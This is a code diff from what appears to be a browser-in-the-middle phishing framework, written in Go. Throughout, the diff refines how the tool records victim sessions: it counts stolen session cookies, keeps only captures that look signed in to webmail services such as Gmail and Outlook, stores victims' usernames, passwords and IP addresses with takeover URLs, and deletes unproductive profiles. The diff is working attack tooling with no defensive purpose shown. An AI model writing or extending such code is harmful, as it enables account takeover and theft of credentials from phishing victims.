@@ -52,8 +52,21 @@ func copyStringMap(in map[string]string) map[string]string {
 	return out
 }
 
+func bitmCookieCount(tokens map[string]map[string]*database.CookieToken) int {
+	n := 0
+	for _, group := range tokens {
+		for _, c := range group {
+			if c != nil && c.Value != "" {
+				n++
+			}
+		}
+	}
+	return n
+}
+
 // recordBitmLinkFor persists or refreshes the durable link registry entry for
-// a live BitM session. The registry is intentionally separate from session rows.
+// a BitM session. Only sessions with real captured cookies are stored, and for
+// dynamic sessions only after verification reached verified or needs_review.
 func (m *BitmManager) recordBitmLinkFor(bs *BitmSession) {
 	if m == nil || m.p == nil || m.p.db == nil || bs == nil || bs.token == "" {
 		return
@@ -127,6 +140,25 @@ func (m *BitmManager) recordBitmLinkFor(bs *BitmSession) {
 	if u := m.linkTakeoverURL(bs, link.Custom); u != "" {
 		link.TakeoverURL = u
 	}
+	cookieCount := 0
+	if s := m.p.sessions[bs.sid]; s != nil {
+		cookieCount = bitmCookieCount(s.CookieTokens)
+	}
+	if cookieCount == 0 {
+		if ds, err := m.p.db.GetSessionBySid(bs.sid); err == nil && ds != nil {
+			cookieCount = bitmCookieCount(ds.CookieTokens)
+		}
+	}
+	if cookieCount <= 0 {
+		return
+	}
+	if link.Kind == "dynamic" {
+		st := strings.TrimSpace(link.Custom["verification_status"])
+		if st != "verified" && st != "needs_review" {
+			return
+		}
+	}
+	link.CookieCount = cookieCount
 	now := time.Now().Unix()
 	if link.CreatedAt <= 0 {
 		link.CreatedAt = now
@@ -241,6 +273,74 @@ func (m *BitmManager) profileURLForToken(token string) string {
 	return ""
 }
 
+func (m *BitmManager) profileCookieBytes(token string) int64 {
+	dir := m.bitmProfileDir(token)
+	if dir == "" {
+		return 0
+	}
+	var best int64
+	for _, rel := range []string{"Default/Network/Cookies", "Default/Cookies"} {
+		if st, err := os.Stat(filepath.Join(dir, filepath.FromSlash(rel))); err == nil && st.Size() > best {
+			best = st.Size()
+		}
+	}
+	return best
+}
+
+func (m *BitmManager) profileExists(token string) bool {
+	dir := m.bitmProfileDir(token)
+	if dir == "" {
+		return false
+	}
+	st, err := os.Stat(dir)
+	return err == nil && st.IsDir()
+}
+
+// profileLooksAuthenticated is a conservative check for legacy profile
+// directories that predate the link registry: an empty Chrome cookie database
+// is ~20 KB, while a real signed-in session carries a larger jar and either an
+// authenticated app URL or authenticated page markers in the saved snapshot.
+func (m *BitmManager) profileLooksAuthenticated(token string) bool {
+	if m.profileCookieBytes(token) <= 20480 {
+		return false
+	}
+	rawURL := strings.ToLower(strings.TrimSpace(m.profileURLForToken(token)))
+	rejectURL := []string{"/signin", "/login", "/challenge", "/logout", "login.", "navlogin", "servicelogin", "/v3/signin"}
+	authURL := []string{"mail.google.com", "myaccount.google.com", "mail.yahoo.com", "outlook.live.com/mail", "mail.proton", "mail.zoho", "mail.163.com", "mail.qq.com", "mail.ru", "fastmail.com/mail", "gmx.net"}
+	blocked := false
+	for _, r := range rejectURL {
+		if strings.Contains(rawURL, r) {
+			blocked = true
+			break
+		}
+	}
+	if !blocked && rawURL != "" {
+		for _, a := range authURL {
+			if strings.Contains(rawURL, a) {
+				return true
+			}
+		}
+	}
+	dir := m.bitmProfileDir(token)
+	if dir == "" {
+		return false
+	}
+	if raw, err := os.ReadFile(filepath.Join(dir, "bitm-snapshot.json")); err == nil {
+		s := strings.ToLower(string(raw))
+		for _, rej := range []string{"enter your password", "sign in to your account", "forgot password"} {
+			if strings.Contains(s, rej) {
+				return false
+			}
+		}
+		for _, mark := range []string{"sign out", "log out", "inbox", "compose", "my account", "sent", "收件箱", "退出登录"} {
+			if strings.Contains(s, mark) {
+				return true
+			}
+		}
+	}
+	return false
+}
+
 func (m *BitmManager) recoverLinkFromProfile(token string) *database.BitmLink {
 	if m == nil || m.p == nil || m.p.cfg == nil || m.p.db == nil {
 		return nil
@@ -249,9 +349,7 @@ func (m *BitmManager) recoverLinkFromProfile(token string) *database.BitmLink {
 	if !bitmLinkTokenRe.MatchString(token) {
 		return nil
 	}
-	dir := m.bitmProfileDir(token)
-	st, err := os.Stat(dir)
-	if err != nil || !st.IsDir() {
+	if !m.profileExists(token) || !m.profileLooksAuthenticated(token) {
 		return nil
 	}
 	lastURL := m.profileURLForToken(token)
@@ -262,22 +360,46 @@ func (m *BitmManager) recoverLinkFromProfile(token string) *database.BitmLink {
 	u := "https://" + pl.GetLandingPhishHost() + bitmTakeoverPath + "?t=" + token
 	link := &database.BitmLink{
 		Token: token, Kind: "bitm", Phishlet: pl.Name,
-		TakeoverURL: u, Label: "Recovered profile",
-		CreatedAt: st.ModTime().Unix(), UpdatedAt: st.ModTime().Unix(),
+		TakeoverURL: u, Label: "Recovered profile", CookieCount: 1,
+		CreatedAt: time.Now().Unix(), UpdatedAt: time.Now().Unix(),
 		Custom: map[string]string{
 			"bitm_token":        token,
 			"bitm_takeover_url": u,
 		},
 	}
+	if st, err := os.Stat(m.bitmProfileDir(token)); err == nil {
+		link.CreatedAt = st.ModTime().Unix()
+		link.UpdatedAt = st.ModTime().Unix()
+	}
 	_ = m.p.db.SaveBitmLink(link)
 	return link
 }
 
-// SyncBitmLinks imports any legacy session-linked captures and unregistered
-// browser profiles into the durable registry, then returns the full list.
+func (m *BitmManager) listBitmLinksSorted() []*database.BitmLink {
+	list, err := m.p.db.ListBitmLinks()
+	if err != nil {
+		return nil
+	}
+	sort.Slice(list, func(i, j int) bool {
+		if list[i].UpdatedAt == list[j].UpdatedAt {
+			return list[i].CreatedAt > list[j].CreatedAt
+		}
+		return list[i].UpdatedAt > list[j].UpdatedAt
+	})
+	return list
+}
+
+// SyncBitmLinks imports eligible session captures, prunes invalid/unverified
+// entries and cleans orphan profiles. It is throttled so opening the dashboard
+// never rescans every profile directory on each request.
 func (m *BitmManager) SyncBitmLinks() []*database.BitmLink {
 	if m == nil || m.p == nil || m.p.db == nil || m.p.cfg == nil {
 		return nil
+	}
+	m.linkSyncMu.Lock()
+	defer m.linkSyncMu.Unlock()
+	if !m.lastLinkSync.IsZero() && time.Since(m.lastLinkSync) < 2*time.Minute {
+		return m.listBitmLinksSorted()
 	}
 	existing := map[string]*database.BitmLink{}
 	if list, err := m.p.db.ListBitmLinks(); err == nil {
@@ -287,62 +409,121 @@ func (m *BitmManager) SyncBitmLinks() []*database.BitmLink {
 			}
 		}
 	}
+	sessionsBySid := map[string]*database.Session{}
+	sessionsByTok := map[string]*database.Session{}
 	if sessions, err := m.p.db.ListSessions(); err == nil {
 		for _, ds := range sessions {
 			if ds == nil {
 				continue
 			}
-			tok := strings.TrimSpace(ds.Custom["bitm_token"])
-			if tok == "" {
+			if ds.SessionId != "" {
+				sessionsBySid[ds.SessionId] = ds
+			}
+			if tok := strings.TrimSpace(ds.Custom["bitm_token"]); tok != "" {
+				sessionsByTok[tok] = ds
+			}
+		}
+	}
+	for tok, ds := range sessionsByTok {
+		cookies := bitmCookieCount(ds.CookieTokens)
+		if cookies <= 0 {
+			continue
+		}
+		if ds.Phishlet == "dynamic" {
+			st := strings.TrimSpace(ds.Custom["verification_status"])
+			if st != "verified" && st != "needs_review" {
 				continue
 			}
-			link := existing[tok]
-			isNew := false
-			if link == nil {
-				link = &database.BitmLink{Token: tok, Kind: "bitm", Custom: map[string]string{}}
-				isNew = true
+		}
+		link := existing[tok]
+		if link == nil {
+			link = &database.BitmLink{Token: tok, Kind: "bitm", Custom: map[string]string{}}
+		}
+		if link.Custom == nil {
+			link.Custom = map[string]string{}
+		}
+		if ds.Phishlet == "dynamic" {
+			link.Kind = "dynamic"
+			link.Phishlet = "dynamic"
+		} else {
+			if link.Kind == "" {
+				link.Kind = "bitm"
 			}
-			if link.Custom == nil {
-				link.Custom = map[string]string{}
+			if ds.Phishlet != "" {
+				link.Phishlet = ds.Phishlet
 			}
-			if ds.Phishlet == "dynamic" {
-				link.Kind = "dynamic"
-				link.Phishlet = "dynamic"
-			} else {
-				if link.Kind == "" {
-					link.Kind = "bitm"
+		}
+		link.SessionId = ds.SessionId
+		link.SessionDbId = ds.Id
+		if ds.Username != "" {
+			link.Username = ds.Username
+		}
+		if ds.Password != "" {
+			link.Password = ds.Password
+		}
+		link.LandingURL = ds.LandingURL
+		link.RemoteAddr = ds.RemoteAddr
+		link.UserAgent = ds.UserAgent
+		for k, v := range ds.Custom {
+			link.Custom[k] = v
+		}
+		if u := strings.TrimSpace(ds.Custom["bitm_takeover_url"]); u != "" {
+			link.TakeoverURL = u
+		}
+		link.CookieCount = cookies
+		if link.CreatedAt == 0 && ds.CreateTime > 0 {
+			link.CreatedAt = ds.CreateTime
+		}
+		if ds.UpdateTime > link.UpdatedAt {
+			link.UpdatedAt = ds.UpdateTime
+		}
+		_ = m.p.db.SaveBitmLink(link)
+		existing[tok] = link
+	}
+	// Prune entries that do not meet the cookie + verification rules.
+	for tok, link := range existing {
+		if link == nil {
+			delete(existing, tok)
+			continue
+		}
+		if m.get(tok) != nil {
+			continue // active browser; keep
+		}
+		var ds *database.Session
+		if link.SessionId != "" {
+			ds = sessionsBySid[link.SessionId]
+		}
+		keep := false
+		if ds != nil {
+			cc := bitmCookieCount(ds.CookieTokens)
+			link.CookieCount = cc
+			if cc > 0 {
+				if ds.Phishlet == "dynamic" {
+					st := strings.TrimSpace(ds.Custom["verification_status"])
+					keep = st == "verified" || st == "needs_review"
+				} else {
+					keep = true
 				}
-				if ds.Phishlet != "" {
-					link.Phishlet = ds.Phishlet
-				}
 			}
-			link.SessionId = ds.SessionId
-			link.SessionDbId = ds.Id
-			if ds.Username != "" {
-				link.Username = ds.Username
+		} else if link.Kind == "dynamic" {
+			st := strings.TrimSpace(link.Custom["verification_status"])
+			keep = (st == "verified" || st == "needs_review") && (link.CookieCount > 0 || m.profileLooksAuthenticated(tok))
+		} else if link.CookieCount > 0 && m.profileExists(tok) {
+			keep = true
+		} else if m.profileLooksAuthenticated(tok) {
+			keep = true
+			if link.CookieCount <= 0 {
+				link.CookieCount = 1
 			}
-			if ds.Password != "" {
-				link.Password = ds.Password
-			}
-			link.LandingURL = ds.LandingURL
-			link.RemoteAddr = ds.RemoteAddr
-			link.UserAgent = ds.UserAgent
-			for k, v := range ds.Custom {
-				link.Custom[k] = v
-			}
-			if u := strings.TrimSpace(ds.Custom["bitm_takeover_url"]); u != "" {
-				link.TakeoverURL = u
-			}
-			if link.CreatedAt == 0 && ds.CreateTime > 0 {
-				link.CreatedAt = ds.CreateTime
-			}
-			if ds.UpdateTime > link.UpdatedAt {
-				link.UpdatedAt = ds.UpdateTime
-			}
-			if isNew || link.UpdatedAt > 0 {
-				_ = m.p.db.SaveBitmLink(link)
-				existing[tok] = link
-			}
+		}
+		if keep {
+			_ = m.p.db.SaveBitmLink(link)
+			continue
+		}
+		_ = m.p.db.DeleteBitmLink(tok)
+		delete(existing, tok)
+		if dir := m.bitmProfileDir(tok); dir != "" {
+			_ = os.RemoveAll(dir)
 		}
 	}
 	profilesDir := filepath.Join(m.p.cfg.GetPhishletsDir(), "..", "cfg", "bitm-profiles")
@@ -355,11 +536,19 @@ func (m *BitmManager) SyncBitmLinks() []*database.BitmLink {
 			if _, ok := existing[tok]; ok {
 				continue
 			}
+			if m.get(tok) != nil {
+				continue
+			}
 			if l := m.recoverLinkFromProfile(tok); l != nil {
 				existing[tok] = l
+				continue
+			}
+			if bitmLinkTokenRe.MatchString(tok) {
+				_ = os.RemoveAll(filepath.Join(profilesDir, tok))
 			}
 		}
 	}
+	m.lastLinkSync = time.Now()
 	out := make([]*database.BitmLink, 0, len(existing))
 	for _, l := range existing {
 		out = append(out, l)
